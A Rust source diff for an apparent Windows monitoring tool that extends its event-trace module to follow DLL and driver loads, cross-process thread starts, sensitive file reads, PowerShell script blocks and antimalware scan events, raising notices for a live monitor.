@@ -6,6 +6,11 @@
 //! process started with its parent: the live monitor names the program behind each change, and an
 //! installation can be recorded together with all its child processes.
 //!
+//! For the live monitor it also follows the DLLs and drivers loaded and the threads started in
+//! another process (loads.rs), the files read (reads.rs, an option) and the scripts run, from
+//! PowerShell's script block events and the antimalware scans (scripts.rs). What deserves a look
+//! there is handed to the monitor as a `Notice`.
+//!
 //! Events are decoded with the schemas Windows publishes for them (TDH) and their fields are found
 //! by name, so that a field added by a later version of Windows does not break the decoding.
 //!
@@ -15,7 +20,7 @@
 //! wrote into the cache is reported instead, when it is known.
 
 use std::cell::RefCell;
-use std::collections::HashMap;
+use std::collections::{HashMap, HashSet};
 use std::ffi::c_void;
 use std::io::Write;
 use std::mem::{size_of, zeroed};
@@ -34,7 +39,7 @@ use windows_sys::Win32::Storage::FileSystem::QueryDosDeviceW;
 use windows_sys::Win32::System::Diagnostics::Etw::{
     CloseTrace, ControlTraceW, EnableTraceEx2, OpenTraceW, ProcessTrace, PropertyParamCount, PropertyParamLength,
     PropertyStruct, QueryAllTracesW, StartTraceW, TdhGetEventInformation, CONTROLTRACE_HANDLE,
-    EVENT_CONTROL_CODE_ENABLE_PROVIDER, EVENT_HEADER_FLAG_32_BIT_HEADER, EVENT_RECORD, EVENT_TRACE_CONTROL_STOP,
+    EVENT_CONTROL_CODE_ENABLE_PROVIDER, EVENT_HEADER_FLAG_32_BIT_HEADER, EVENT_RECORD, EVENT_TRACE_CONTROL_QUERY, EVENT_TRACE_CONTROL_STOP,
     EVENT_TRACE_LOGFILEW, EVENT_TRACE_PROPERTIES, EVENT_TRACE_REAL_TIME_MODE, PROCESSTRACE_HANDLE,
     PROCESS_TRACE_MODE_EVENT_RECORD, PROCESS_TRACE_MODE_REAL_TIME, TRACE_EVENT_INFO, WNODE_FLAG_TRACED_GUID,
 };
@@ -45,7 +50,10 @@ use windows_sys::Win32::System::Threading::{
     GetCurrentProcess, OpenProcess, OpenProcessToken, QueryFullProcessImageNameW, PROCESS_QUERY_LIMITED_INFORMATION,
 };
 
+use crate::loads::{LoadLog, ThreadFilter};
 use crate::netwatch::{NetWatch, Proto};
+use crate::reads::ReadLog;
+use crate::scripts::{Content, Parts, ScriptLog, Seen};
 use crate::win::{self, from_wide, wide};
 
 const PROCESS_PROVIDER: GUID = GUID::from_u128(0x22fb2cd6_0e7b_422b_a0c7_2fad1fd0e716);
@@ -63,11 +71,32 @@ const DNS_KEYWORDS: u64 = 0x8000_0000_0000_0000;
 const NETWORK_EVENTS: [u16; 12] = [10, 11, 12, 15, 26, 27, 28, 31, 42, 43, 58, 59];
 /// The DNS events read: a lookup done (with its program), the answer received
 const DNS_EVENTS: [u16; 2] = [3008, 3020];
+/// Microsoft-Windows-PowerShell: the script blocks PowerShell runs.
+const POWERSHELL_PROVIDER: GUID = GUID::from_u128(0xa0c1853b_5c40_4b15_8766_3cf1c58f985a);
+/// Microsoft-Antimalware-Scan-Interface: what each antimalware scan (AMSI) saw.
+const AMSI_PROVIDER: GUID = GUID::from_u128(0x2a576b87_09a7_520e_c21a_4942f0271d67);
+/// Runspace: PowerShell's script block events.
+const POWERSHELL_KEYWORDS: u64 = 0x1;
+/// The scan events of AMSI.
+const AMSI_KEYWORDS: u64 = 0x1;
+/// The PowerShell events read: a script block (or part of one) about to run.
+const POWERSHELL_EVENTS: [u16; 1] = [4104];
+/// The AMSI events read: a scan, with what it saw.
+const AMSI_EVENTS: [u16; 1] = [1101];
 
 /// WINEVENT_KEYWORD_PROCESS: process start and stop.
 const PROCESS_KEYWORDS: u64 = 0x10;
+/// WINEVENT_KEYWORD_THREAD: threads started (ThreadStart, event 3), to see the ones a process
+/// starts in another one.
+const THREAD_KEYWORDS: u64 = 0x20;
+/// WINEVENT_KEYWORD_IMAGE: DLLs, programs and drivers loaded (ImageLoad, event 5).
+const IMAGE_KEYWORDS: u64 = 0x40;
 /// FILENAME (names of file keys), WRITE, DELETE_PATH, RENAME_SETLINK_PATH, CREATE_NEW_FILE.
 const FILE_KEYWORDS: u64 = 0x10 | 0x200 | 0x400 | 0x800 | 0x1000;
+/// FILENAME alone: the names of file keys, for the reads when writes are not followed.
+const FILE_NAME_KEYWORDS: u64 = 0x10;
+/// READ: files read (Read, event 15), the live monitor's option.
+const FILE_READ_KEYWORDS: u64 = 0x100;
 /// SetSecurityKey, SetValueKey, DeleteValueKey, CreateKey, OpenKey, DeleteKey. OpenKey gives the
 /// name of each key object: the other events often name a key only by its object, or relative to
 /// the key it was opened from, and leave the base name empty.
@@ -79,6 +108,10 @@ const MAX_UNNAMED: usize = 50_000;
 /// Registry events written by DELTASCOPE_ETW_DUMP, at most.
 const MAX_DUMPED: usize = 200_000;
 const TRACE_LEVEL_INFORMATION: u8 = 4;
+/// PowerShell writes the script blocks that are not suspicious at this level.
+const TRACE_LEVEL_VERBOSE: u8 = 5;
+/// Notices waiting for the live monitor, at most; more are counted as lost.
+const MAX_NOTICES: usize = 10_000;
 
 /// Writes are remembered this long by the live monitor (a recording keeps everything).
 const RETENTION: u64 = 5 * 60 * 10_000_000;
@@ -96,6 +129,8 @@ const EVENT_TRACE_FLAG_PROCESS: u32 = 0x1;
 const KERNEL_PROCESS_START: u8 = 1;
 /// Process id of "System", which also makes the writes Windows delays (cache, mapped files).
 pub const SYSTEM_PID: u32 = 4;
+/// The program named for the drivers loaded into the kernel.
+const KERNEL_PROGRAM: &str = "System";
 const INVALID_PROCESSTRACE_HANDLE: u64 = u64::MAX;
 
 // ---------------------------------------------------------------------------------------------
@@ -113,6 +148,45 @@ pub struct Process {
     pub started: u64,
     /// FILETIME (UTC) when it ended.
     pub exited: Option<u64>,
+}
+
+/// What a trace session follows.
+#[derive(Default)]
+pub struct TraceOptions {
+    /// Remember every write and every process until the trace stops (for a recording);
+    /// otherwise only the last few minutes are kept.
+    pub keep_all: bool,
+    /// Name the programs that write files and registry values.
+    pub changes: bool,
+    /// Follow the network activity of each program (see netwatch.rs).
+    pub network: bool,
+    /// The processes started (live monitor).
+    pub procs: Option<Arc<crate::proclog::ProcLog>>,
+    /// The DLLs and drivers loaded (live monitor).
+    pub loads: Option<Arc<LoadLog>>,
+    /// Report the threads a process starts in another one (live monitor).
+    pub threads: bool,
+    /// The files read (live monitor option).
+    pub reads: Option<Arc<ReadLog>>,
+    /// The scripts run (live monitor).
+    pub scripts: Option<Arc<ScriptLog>>,
+    /// Where what deserves a look goes (live monitor).
+    pub notices: Option<crossbeam_channel::Sender<Notice>>,
+}
+
+/// Something the trace saw that deserves a look: the live monitor makes an event of each.
+#[derive(Clone, Debug)]
+pub enum Notice {
+    /// A driver loaded into the kernel, the first time its path loads while watching.
+    Driver { path: Arc<str>, time: u64 },
+    /// A DLL whose path deserves a look (`reason`), the first time it loads while watching.
+    Dll { pid: u32, program: Arc<str>, path: Arc<str>, reason: &'static str, time: u64 },
+    /// A thread started by `creator` in `target`, another process, at the address `start`.
+    Thread { creator: u32, creator_image: Arc<str>, target: u32, target_image: Arc<str>, thread: u32, start: u64, time: u64 },
+    /// A sensitive file read by a program it does not belong to, the first time.
+    Read { pid: u32, program: Arc<str>, path: Arc<str>, kind: crate::reads::Kind, time: u64 },
+    /// A new script that deserves a look.
+    Script(crate::scripts::Script),
 }
 
 /// A program that wrote a file or a registry value.
@@ -182,9 +256,14 @@ impl Writers {
     }
 }
 
-/// Name of an open file, in upper case (the lookup key of `files`).
+/// Name of an open file.
 struct FileName {
+    /// In upper case (the lookup key of `files`).
     upper: Arc<str>,
+    /// As Windows gave it, when the reads are followed.
+    path: Option<Arc<str>>,
+    /// What it holds, when the reads are followed and it is sensitive.
+    kind: Option<crate::reads::Kind>,
 }
 
 /// Names of registry key objects ("\REGISTRY\…"), from the OpenKey and CreateKey events. Two
@@ -342,8 +421,6 @@ struct State {
     by_pid: HashMap<u32, Process>,
     /// Every process started since the trace began, in order (recordings only).
     history: Vec<Process>,
-    /// File key → name of the open file.
-    names: HashMap<u64, FileName>,
     /// Upper-case path → its writers.
     files: HashMap<Arc<str>, Writers>,
     /// Upper-case "KEY" or "KEY\u{1}VALUE" → its writers.
@@ -360,6 +437,8 @@ struct Shared {
     events: AtomicU64,
     /// Time of the most recent event (FILETIME), to know how far the trace has come.
     latest: AtomicU64,
+    /// Notices lost because the live monitor did not take them fast enough.
+    notices_lost: AtomicU64,
 }
 
 impl Shared {
@@ -386,6 +465,10 @@ pub struct Tracer {
     network: Option<Arc<NetWatch>>,
     /// The second session, that gives the command line of every process started
     kernel: Option<Session>,
+    /// Whether PowerShell's script block events and the antimalware scans could be followed
+    script_sources: (bool, bool),
+    /// Events Windows could not deliver (events, buffers), read at most once a second
+    lost: Mutex<(Option<Instant>, u64, u64)>,
 }
 
 /// A trace session read by a thread of its own.
@@ -514,11 +597,8 @@ impl Handler for KernelConsumer {
 }
 
 impl Tracer {
-    /// Starts a trace session. `keep_all`: remember every write and every process until the trace
-    /// stops (for a recording); otherwise only the last few minutes are kept. `changes`: name the
-    /// programs that write files and registry values; `network`: follow the network activity of
-    /// each program (see netwatch.rs).
-    pub fn start(keep_all: bool, changes: bool, network: bool, procs: Option<Arc<crate::proclog::ProcLog>>) -> Result<Tracer, String> {
+    /// Starts a trace session that follows what `o` asks for.
+    pub fn start(o: TraceOptions) -> Result<Tracer, String> {
         if !win::is_admin() {
             return Err("only administrators can see which program made each change".into());
         }
@@ -541,13 +621,14 @@ impl Tracer {
         }
         let shared = Arc::new(Shared {
             state: Mutex::new(State::default()),
-            keep_all,
+            keep_all: o.keep_all,
             events: AtomicU64::new(0),
             latest: AtomicU64::new(win::filetime_now()),
+            notices_lost: AtomicU64::new(0),
         });
         let user_sid = current_user_sid().unwrap_or_default();
         let trace = Arc::new(AtomicU64::new(INVALID_PROCESSTRACE_HANDLE));
-        let net = network.then(|| NetWatch::new(crate::netwatch::Source::Trace));
+        let net = o.network.then(|| NetWatch::new(crate::netwatch::Source::Trace));
         let mut tracer = Tracer {
             shared: shared.clone(),
             name: name.clone(),
@@ -558,6 +639,8 @@ impl Tracer {
             control_set: current_control_set(),
             network: net.clone(),
             kernel: None,
+            script_sources: (false, false),
+            lost: Mutex::new((None, 0, 0)),
         };
 
         // The consumer first, so that no event is lost between enabling a provider and reading.
@@ -571,8 +654,18 @@ impl Tracer {
             dump: Dump::open(),
             own_pid: std::process::id(),
             net,
-            net_images: RefCell::new(HashMap::new()),
-            procs: procs.clone(),
+            images: RefCell::new(HashMap::new()),
+            procs: o.procs.clone(),
+            names: RefCell::new(HashMap::new()),
+            windows_dlls: if o.loads.is_some() { crate::loads::windows_dll_names() } else { HashSet::new() },
+            kernel_program: Arc::from(KERNEL_PROGRAM),
+            loads: o.loads.clone(),
+            threads: o.threads.then(|| RefCell::new(ThreadFilter::default())),
+            reads: o.reads.clone(),
+            read_pids: RefCell::new((u64::MAX, HashMap::new())),
+            scripts: o.scripts.clone(),
+            parts: RefCell::new(Parts::default()),
+            notices: o.notices,
         };
         let thread = std::thread::Builder::new()
             .name("event trace".into())
@@ -582,33 +675,47 @@ impl Tracer {
         if !rx.recv_timeout(Duration::from_secs(5)).unwrap_or(false) {
             return Err("the event trace could not be read".into());
         }
-        let mut providers = vec![(PROCESS_PROVIDER, PROCESS_KEYWORDS)];
-        if changes {
-            providers.extend([(FILE_PROVIDER, FILE_KEYWORDS), (REGISTRY_PROVIDER, REGISTRY_KEYWORDS)]);
+        let mut process = PROCESS_KEYWORDS;
+        if o.loads.is_some() {
+            process |= IMAGE_KEYWORDS;
         }
-        if network {
-            providers.extend([(NETWORK_PROVIDER, NETWORK_KEYWORDS), (DNS_PROVIDER, DNS_KEYWORDS)]);
+        if o.threads {
+            process |= THREAD_KEYWORDS;
         }
-        for (guid, keywords) in providers {
+        let mut providers = vec![(PROCESS_PROVIDER, process, TRACE_LEVEL_INFORMATION)];
+        if o.changes || o.reads.is_some() {
+            let mut file = if o.changes { FILE_KEYWORDS } else { FILE_NAME_KEYWORDS };
+            if o.reads.is_some() {
+                file |= FILE_READ_KEYWORDS;
+            }
+            providers.push((FILE_PROVIDER, file, TRACE_LEVEL_INFORMATION));
+        }
+        if o.changes {
+            providers.push((REGISTRY_PROVIDER, REGISTRY_KEYWORDS, TRACE_LEVEL_INFORMATION));
+        }
+        if o.network {
+            providers.extend([(NETWORK_PROVIDER, NETWORK_KEYWORDS, TRACE_LEVEL_INFORMATION), (DNS_PROVIDER, DNS_KEYWORDS, TRACE_LEVEL_INFORMATION)]);
+        }
+        if o.scripts.is_some() {
+            // Script blocks that PowerShell does not find suspicious are verbose
+            providers.extend([(POWERSHELL_PROVIDER, POWERSHELL_KEYWORDS, TRACE_LEVEL_VERBOSE), (AMSI_PROVIDER, AMSI_KEYWORDS, TRACE_LEVEL_INFORMATION)]);
+        }
+        for (guid, keywords, level) in providers {
             let err = unsafe {
-                EnableTraceEx2(
-                    CONTROLTRACE_HANDLE { Value: session.Value },
-                    &guid,
-                    EVENT_CONTROL_CODE_ENABLE_PROVIDER,
-                    TRACE_LEVEL_INFORMATION,
-                    keywords,
-                    0,
-                    0,
-                    null(),
-                )
+                EnableTraceEx2(CONTROLTRACE_HANDLE { Value: session.Value }, &guid, EVENT_CONTROL_CODE_ENABLE_PROVIDER, level, keywords, 0, 0, null())
             };
-            // Without the DNS client's events, hosts are shown by their address
-            if err != 0 && !guid_eq(&guid, &DNS_PROVIDER) {
+            if guid_eq(&guid, &POWERSHELL_PROVIDER) {
+                tracer.script_sources.0 = err == 0;
+            } else if guid_eq(&guid, &AMSI_PROVIDER) {
+                tracer.script_sources.1 = err == 0;
+            } else if err != 0 && !guid_eq(&guid, &DNS_PROVIDER) {
+                // Without the DNS client's events, hosts are shown by their address; without
+                // PowerShell's or the antimalware scans', fewer scripts are seen
                 return Err(format!("a kernel event provider could not be enabled: {}", win::error_message(err)));
             }
         }
         // The command lines of the processes started
-        if let Some(log) = procs {
+        if let Some(log) = o.procs {
             tracer.kernel = start_kernel_processes(log);
         }
         // After enabling the process provider: a process started meanwhile is in both, once.
@@ -755,6 +862,36 @@ impl Tracer {
     /// Whether the command line of every process started is traced.
     pub fn traces_command_lines(&self) -> bool {
         self.kernel.is_some()
+    }
+
+    /// Whether PowerShell's script block events, and the antimalware scans, are followed.
+    pub fn script_sources(&self) -> (bool, bool) {
+        self.script_sources
+    }
+
+    /// Notices the live monitor did not take fast enough.
+    pub fn notices_lost(&self) -> u64 {
+        self.shared.notices_lost.load(Relaxed)
+    }
+
+    /// Events Windows could not deliver because the session's buffers were full: (events,
+    /// buffers of events). Asked to Windows at most once a second.
+    pub fn lost(&self) -> (u64, u64) {
+        let mut l = self.lost.lock().unwrap_or_else(|e| e.into_inner());
+        if l.0.is_some_and(|t| t.elapsed() < Duration::from_secs(1)) {
+            return (l.1, l.2);
+        }
+        l.0 = Some(Instant::now());
+        let session = self.session.load(Relaxed);
+        if session != 0 {
+            let mut props = Properties::new(&self.name);
+            if unsafe { ControlTraceW(CONTROLTRACE_HANDLE { Value: session }, null(), props.as_mut(), EVENT_TRACE_CONTROL_QUERY) } == 0 {
+                let p = unsafe { &*props.as_mut() };
+                l.1 = p.EventsLost as u64;
+                l.2 = p.RealTimeBuffersLost as u64;
+            }
+        }
+        (l.1, l.2)
     }
 
     /// Ends the session. The events still in its buffers are read first (at most a few seconds).
@@ -1004,10 +1141,14 @@ fn device_map() -> Vec<(String, String)> {
     out
 }
 
-/// "\Device\HarddiskVolume3\Windows\x.dll" → "C:\Windows\x.dll".
+/// "\Device\HarddiskVolume3\Windows\x.dll" → "C:\Windows\x.dll". Drivers loaded early are named
+/// "\SystemRoot\…", or from the root of the system drive ("\Windows\…").
 fn dos_path(nt: &str, devices: &[(String, String)]) -> String {
     if let Some(rest) = nt.strip_prefix(r"\??\") {
         return rest.to_string();
+    }
+    if let Some(rest) = strip_prefix_ci(nt, r"\SystemRoot\") {
+        return format!(r"{}\{}", win::windows_dir(), rest);
     }
     for (dev, drive) in devices {
         if nt.len() >= dev.len()
@@ -1020,6 +1161,10 @@ fn dos_path(nt: &str, devices: &[(String, String)]) -> String {
     }
     if let Some(rest) = strip_prefix_ci(nt, r"\Device\Mup\") {
         return format!(r"\\{}", rest);
+    }
+    if nt.starts_with('\\') && !nt.starts_with(r"\\") && !starts_with_ci(nt, r"\Device\") {
+        let drive = win::windows_dir().get(..2).unwrap_or("C:");
+        return format!("{}{}", drive, nt);
     }
     nt.to_string()
 }
@@ -1068,10 +1213,31 @@ struct Consumer {
     dump: Option<RefCell<Dump>>,
     own_pid: u32,
     net: Option<Arc<NetWatch>>,
-    /// The program of each process ID, for the network events (cleared when a process starts or ends)
-    net_images: RefCell<HashMap<u32, Arc<str>>>,
+    /// The program of each process ID, for the frequent events (network, loads, reads, threads),
+    /// cleared when a process starts or ends
+    images: RefCell<HashMap<u32, Arc<str>>>,
     /// The processes started, for the live monitor
     procs: Option<Arc<crate::proclog::ProcLog>>,
+    /// File key → name of the open file
+    names: RefCell<HashMap<u64, FileName>>,
+    /// The file names of the DLLs in System32, lower case (when the loads are followed)
+    windows_dlls: HashSet<Box<str>>,
+    /// The program named for the drivers
+    kernel_program: Arc<str>,
+    /// The DLLs and drivers loaded, for the live monitor
+    loads: Option<Arc<LoadLog>>,
+    /// Which threads started in another process deserve a look, when they are followed
+    threads: Option<RefCell<ThreadFilter>>,
+    /// The files read, for the live monitor
+    reads: Option<Arc<ReadLog>>,
+    /// Whether the reads of each process are kept, for this version of the program filter
+    read_pids: RefCell<(u64, HashMap<u32, bool>)>,
+    /// The scripts run, for the live monitor
+    scripts: Option<Arc<ScriptLog>>,
+    /// PowerShell's script blocks in several parts
+    parts: RefCell<Parts>,
+    /// Where what deserves a look goes
+    notices: Option<crossbeam_channel::Sender<Notice>>,
 }
 
 /// What reads the events of a session.
@@ -1126,6 +1292,16 @@ fn guid_eq(a: &GUID, b: &GUID) -> bool {
     a.data1 == b.data1 && a.data2 == b.data2 && a.data3 == b.data3 && a.data4 == b.data4
 }
 
+/// The first 4 bytes of an event's data, as a number.
+fn first_u32(rec: &EVENT_RECORD) -> Option<u32> {
+    if rec.UserData.is_null() || rec.UserDataLength < 4 {
+        return None;
+    }
+    let mut b = [0u8; 4];
+    unsafe { std::ptr::copy_nonoverlapping(rec.UserData as *const u8, b.as_mut_ptr(), 4) };
+    Some(u32::from_le_bytes(b))
+}
+
 impl Consumer {
     fn handle(&self, rec: &EVENT_RECORD) {
         let h = &rec.EventHeader;
@@ -1139,15 +1315,26 @@ impl Consumer {
             4
         } else if guid_eq(&h.ProviderId, &DNS_PROVIDER) {
             5
+        } else if guid_eq(&h.ProviderId, &POWERSHELL_PROVIDER) {
+            6
+        } else if guid_eq(&h.ProviderId, &AMSI_PROVIDER) {
+            7
         } else {
             return;
         };
         let id = h.EventDescriptor.Id;
-        let wanted = (matches!((provider, id), (1, 10 | 11 | 16 | 26 | 27 | 30) | (2, 1 | 2 | 3 | 5 | 6 | 15) | (3, 1 | 2))
+        let wanted = (matches!((provider, id), (1, 10 | 11 | 15 | 16 | 26 | 27 | 30) | (2, 1 | 2 | 3 | 5 | 6 | 15) | (3, 1 | 2 | 3 | 5))
             || (provider == 4 && NETWORK_EVENTS.contains(&id))
-            || (provider == 5 && DNS_EVENTS.contains(&id)))
+            || (provider == 5 && DNS_EVENTS.contains(&id))
+            || (provider == 6 && POWERSHELL_EVENTS.contains(&id))
+            || (provider == 7 && AMSI_EVENTS.contains(&id)))
             // DeltaScope opens every key when it takes a snapshot of the registry
-            && !(provider == 2 && id == 2 && h.ProcessId == self.own_pid);
+            && !(provider == 2 && id == 2 && h.ProcessId == self.own_pid)
+            // Reads: not DeltaScope's own (its checks and copies), nor those of System (the cache)
+            && !(provider == 1 && id == 15 && (h.ProcessId == self.own_pid || h.ProcessId <= SYSTEM_PID))
+            // The threads a process starts in itself, by far the most: its first field is the
+            // process the thread starts in, the header's the one that starts it
+            && !(provider == 3 && id == 3 && first_u32(rec) == Some(h.ProcessId));
         self.shared.events.fetch_add(1, Relaxed);
         let time = h.TimeStamp as u64;
         self.shared.latest.fetch_max(time, Relaxed);
@@ -1166,27 +1353,186 @@ impl Consumer {
         match provider {
             1 => self.on_file(id, &f, pid, time),
             2 => self.on_registry(id, &f, pid, time),
-            3 => self.on_process(id, &f, time),
+            3 => match id {
+                3 => self.on_thread(&f, pid, time),
+                5 => self.on_image(&f, time),
+                _ => self.on_process(id, &f, time),
+            },
             4 => self.on_network(id, &f, time),
-            _ => self.on_dns(id, &f, pid, time),
+            5 => self.on_dns(id, &f, pid, time),
+            6 => self.on_powershell(&f, pid, time),
+            7 => self.on_amsi(&f, pid, time),
+            _ => {}
         }
     }
 
-    /// The program of a process, for the network events.
-    fn net_image(&self, pid: u32) -> Arc<str> {
-        if let Some(i) = self.net_images.borrow().get(&pid) {
+    /// The program of a process, for the frequent events.
+    fn cached_image(&self, pid: u32) -> Arc<str> {
+        if let Some(i) = self.images.borrow().get(&pid) {
             return i.clone();
         }
         let image = if pid == u32::MAX { Arc::from("Unknown program") } else { self.image(&self.shared.lock(), pid) };
         // A process not known yet is looked for again at its next event
         if !image.starts_with("process ") {
-            let mut c = self.net_images.borrow_mut();
+            let mut c = self.images.borrow_mut();
             if c.len() >= 20_000 {
                 c.clear();
             }
             c.insert(pid, image.clone());
         }
         image
+    }
+
+    /// Hands a notice to the live monitor; counted as lost when it does not keep up.
+    fn notice(&self, n: Notice) {
+        let Some(tx) = &self.notices else { return };
+        if tx.len() >= MAX_NOTICES || tx.send(n).is_err() {
+            self.shared.notices_lost.fetch_add(1, Relaxed);
+        }
+    }
+
+    /// A DLL, program or driver loaded (ImageLoad).
+    fn on_image(&self, f: &Fields, time: u64) {
+        let Some(log) = &self.loads else { return };
+        let (Some(pid), Some(name)) = (f.num("ProcessID"), f.text("ImageName")) else { return };
+        let pid = pid as u32;
+        // DeltaScope's own (the signature checks load DLLs)
+        if pid == self.own_pid {
+            return;
+        }
+        // Drivers are loaded into the kernel: process 0
+        let driver = pid == 0;
+        let path = dos_path(&name, &self.devices);
+        let program = if driver { self.kernel_program.clone() } else { self.cached_image(pid) };
+        let (base, size) = (f.num("ImageBase").unwrap_or(0), f.num("ImageSize").unwrap_or(0));
+        let reason = |p: &str| if driver { Some(crate::loads::DRIVER_REASON) } else { crate::loads::dll_reason(p, &self.windows_dlls) };
+        let added = log.add(pid, &program, &path, base, size, time, driver, reason);
+        if !added.first {
+            return;
+        }
+        match (driver, added.reason) {
+            (true, _) => self.notice(Notice::Driver { path: Arc::from(path), time }),
+            (false, Some(reason)) => self.notice(Notice::Dll { pid, program, path: Arc::from(path), reason, time }),
+            (false, None) => {}
+        }
+    }
+
+    /// A thread started by a process (`creator`, the header's) in another one (ThreadStart).
+    fn on_thread(&self, f: &Fields, creator: u32, time: u64) {
+        let Some(filter) = &self.threads else { return };
+        let Some(target) = f.num("ProcessID").map(|p| p as u32) else { return };
+        if creator == target || creator <= SYSTEM_PID || target <= SYSTEM_PID {
+            return;
+        }
+        let target_image = self.cached_image(target);
+        let creator_image = self.cached_image(creator);
+        let known = !target_image.starts_with("process ");
+        if !filter.borrow_mut().deserves_a_look(creator, target, self.own_pid, &creator_image, known) {
+            return;
+        }
+        // Where the program asked the thread to start; the kernel's address is a wrapper of ntdll
+        let start = f.num("Win32StartAddr").filter(|&a| a != 0).or_else(|| f.num("StartAddr")).unwrap_or(0);
+        let thread = f.num("ThreadID").unwrap_or(0) as u32;
+        self.notice(Notice::Thread { creator, creator_image, target, target_image, thread, start, time });
+    }
+
+    /// A file read: kept when its program is one the user chose, or the file is sensitive.
+    fn on_read(&self, f: &Fields, pid: u32, time: u64) {
+        let Some(log) = &self.reads else { return };
+        let Some(key) = f.num("FileKey") else { return };
+        let (upper, path, kind) = {
+            let names = self.names.borrow();
+            let Some(n) = names.get(&key) else { return };
+            (n.upper.clone(), n.path.clone().unwrap_or_else(|| n.upper.clone()), n.kind)
+        };
+        if kind.is_none() && !self.reads_kept(log, pid) {
+            return;
+        }
+        let program = self.cached_image(pid);
+        if log.add(pid, &program, &path, &upper, f.num("IOSize").unwrap_or(0), time, kind) {
+            if let Some(kind) = kind {
+                self.notice(Notice::Read { pid, program, path, kind, time });
+            }
+        }
+    }
+
+    /// Whether the reads of this process are kept (the program filter shows it).
+    fn reads_kept(&self, log: &ReadLog, pid: u32) -> bool {
+        let version = log.programs_version();
+        {
+            let c = self.read_pids.borrow();
+            if let Some(&k) = c.1.get(&pid).filter(|_| c.0 == version) {
+                return k;
+            }
+        }
+        let image = self.cached_image(pid);
+        let keep = log.keeps(&image, pid);
+        let mut c = self.read_pids.borrow_mut();
+        if c.0 != version || c.1.len() >= 20_000 {
+            *c = (version, HashMap::new());
+        }
+        // A process not known yet is looked at again at its next read
+        if !image.starts_with("process ") {
+            c.1.insert(pid, keep);
+        }
+        keep
+    }
+
+    /// A script block PowerShell runs (or part of one).
+    fn on_powershell(&self, f: &Fields, pid: u32, time: u64) {
+        let Some(log) = &self.scripts else { return };
+        let (Some(text), Some(id)) = (f.text("ScriptBlockText"), f.text("ScriptBlockId")) else { return };
+        let number = f.num("MessageNumber").unwrap_or(1) as u32;
+        let total = f.num("MessageTotal").unwrap_or(1) as u32;
+        let Some((text, first)) = self.parts.borrow_mut().add(pid, &id, number, total, text, time) else { return };
+        if text.trim().is_empty() {
+            return;
+        }
+        let program = self.cached_image(pid);
+        let file = f.text("Path").unwrap_or_default();
+        let size = text.encode_utf16().count() as u64 * 2;
+        let seen = Seen {
+            pid,
+            program: &program,
+            time: first,
+            language: "PowerShell",
+            source: crate::scripts::SCRIPT_BLOCK,
+            file: &file,
+            content: Content::Text(text),
+            size,
+            malicious: false,
+        };
+        if let Some(s) = log.add(seen) {
+            self.notice(Notice::Script(s));
+        }
+    }
+
+    /// What an antimalware scan saw (AMSI).
+    fn on_amsi(&self, f: &Fields, pid: u32, time: u64) {
+        let Some(log) = &self.scripts else { return };
+        let Some(bytes) = f.bytes("content").filter(|b| !b.is_empty()) else { return };
+        let app = f.text("appname").unwrap_or_default();
+        let language = crate::scripts::amsi_language(&app);
+        let content = crate::scripts::amsi_content(bytes, language);
+        if matches!(&content, Content::Text(t) if t.trim().is_empty()) {
+            return;
+        }
+        let program = self.cached_image(pid);
+        let file = f.text("contentname").unwrap_or_default();
+        let seen = Seen {
+            pid,
+            program: &program,
+            time,
+            language,
+            source: crate::scripts::AMSI,
+            file: &file,
+            content,
+            size: f.num("originalsize").unwrap_or(bytes.len() as u64),
+            malicious: f.num("scanResult").is_some_and(crate::scripts::amsi_malicious),
+        };
+        if let Some(s) = log.add(seen) {
+            self.notice(Notice::Script(s));
+        }
     }
 
     fn on_network(&self, id: u16, f: &Fields, time: u64) {
@@ -1206,7 +1552,7 @@ impl Consumer {
         // Network byte order too
         let port = |name: &str| f.num(name).map(|p| (p as u16).swap_bytes());
         let (Some(d), Some(s), Some(dp), Some(sp)) = (addr("daddr"), addr("saddr"), port("dport"), port("sport")) else { return };
-        let image = self.net_image(pid);
+        let image = self.cached_image(pid);
         match id {
             12 | 28 => net.connection(pid, &image, (s, sp), (d, dp), false, time),
             15 | 31 => net.connection(pid, &image, (s, sp), (d, dp), true, time),
@@ -1223,7 +1569,7 @@ impl Consumer {
         let Some(name) = f.text("QueryName") else { return };
         let results = f.text("QueryResults").unwrap_or_default();
         if id == 3008 {
-            let image = self.net_image(pid);
+            let image = self.cached_image(pid);
             net.lookup(pid, &image, &name, f.num("QueryStatus").unwrap_or(0) as u32, &results, time);
         } else {
             net.names_found(&name, &results);
@@ -1244,7 +1590,16 @@ impl Consumer {
     fn on_process(&self, id: u16, f: &Fields, time: u64) {
         let Some(pid) = f.num("ProcessID") else { return };
         let pid = pid as u32;
-        self.net_images.borrow_mut().remove(&pid);
+        self.images.borrow_mut().remove(&pid);
+        self.read_pids.borrow_mut().1.remove(&pid);
+        if id == 1 {
+            if let Some(log) = &self.loads {
+                log.process_started(pid);
+            }
+            if let Some(t) = &self.threads {
+                t.borrow_mut().process_started(pid);
+            }
+        }
         // Read before the process ends: the kernel session may give it too
         let command_line = (id == 1 && self.procs.is_some())
             .then(|| crate::scan::system::process_path_and_command_line(pid).1)
@@ -1280,7 +1635,7 @@ impl Consumer {
                 }
                 st.by_pid.insert(pid, p);
             }
-            _ => {
+            2 => {
                 if let Some(log) = &self.procs {
                     log.exited(pid, time, f.num("ExitCode").map(|c| c as u32));
                 }
@@ -1293,33 +1648,45 @@ impl Consumer {
                     }
                 }
             }
+            _ => {}
         }
         self.prune(&mut st, time);
     }
 
     fn on_file(&self, id: u16, f: &Fields, pid: u32, time: u64) {
-        let mut st = self.shared.lock();
         match id {
             // NameCreate: the name of a file key, given when the file is first opened
             10 => {
                 let (Some(key), Some(name)) = (f.num("FileKey"), f.text("FileName")) else { return };
-                if st.names.len() >= MAX_FILE_NAMES {
-                    st.names.clear();
+                let mut names = self.names.borrow_mut();
+                if names.len() >= MAX_FILE_NAMES {
+                    names.clear();
                 }
                 let path = dos_path(&name, &self.devices);
                 let upper: Arc<str> = Arc::from(path.to_uppercase());
-                st.names.insert(key, FileName { upper });
+                let (path, kind) = match self.reads {
+                    Some(_) => (Some(Arc::from(path)), crate::reads::sensitive(&upper)),
+                    None => (None, None),
+                };
+                names.insert(key, FileName { upper, path, kind });
+                return;
             }
             // NameDelete: the file key is gone
             11 => {
                 if let Some(key) = f.num("FileKey") {
-                    st.names.remove(&key);
+                    self.names.borrow_mut().remove(&key);
                 }
+                return;
             }
+            15 => return self.on_read(f, pid, time),
+            _ => {}
+        }
+        let mut st = self.shared.lock();
+        match id {
             // Write
             16 => {
                 let Some(key) = f.num("FileKey") else { return };
